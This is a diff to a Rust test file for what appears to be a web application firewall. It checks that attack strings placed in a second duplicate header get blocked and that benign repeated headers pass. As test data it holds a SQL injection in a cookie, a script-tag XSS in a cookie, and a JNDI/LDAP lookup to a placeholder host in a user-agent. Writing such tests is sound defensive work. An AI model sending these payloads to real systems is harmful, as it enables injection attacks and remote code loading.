@@ -247,3 +247,62 @@ fn f13_multipart_preamble_and_decoy_boundary() {
         "normal form with dashes",
     );
 }
+
+fn get_with_headers(prog: &Program, headers: &[(&str, &str)]) -> Verdict {
+    let mut builder = RequestView::builder()
+        .method(Bytes::from_static(b"GET"))
+        .target(Bytes::from_static(b"/"));
+    for (name, value) in headers {
+        builder = builder.header(
+            Bytes::from(name.as_bytes().to_vec()),
+            Bytes::from(value.as_bytes().to_vec()),
+        );
+    }
+    prog.evaluate(&ExecutionContext::new(
+        builder.build(),
+        EngineConfig::default(),
+    ))
+}
+
+#[test]
+fn f16_payload_in_a_second_duplicate_header() {
+    let prog = program();
+    assert_blocked(
+        &get_with_headers(
+            &prog,
+            &[("cookie", "session=abc"), ("cookie", "id=1' OR '1'='1' --")],
+        ),
+        "sqli in second cookie header",
+    );
+    assert_blocked(
+        &get_with_headers(
+            &prog,
+            &[("cookie", "a=b"), ("cookie", "c=<script>alert(1)</script>")],
+        ),
+        "xss in second cookie header",
+    );
+    assert_blocked(
+        &get_with_headers(
+            &prog,
+            &[
+                ("user-agent", "Mozilla/5.0"),
+                ("user-agent", "${jndi:ldap://x.example/a}"),
+            ],
+        ),
+        "jndi in second user-agent",
+    );
+    assert_allowed(
+        &get_with_headers(
+            &prog,
+            &[("cookie", "session=abc; theme=dark"), ("cookie", "lang=fr")],
+        ),
+        "split cookie headers",
+    );
+    assert_allowed(
+        &get_with_headers(
+            &prog,
+            &[("accept", "text/html"), ("accept", "application/json")],
+        ),
+        "repeated accept",
+    );
+}
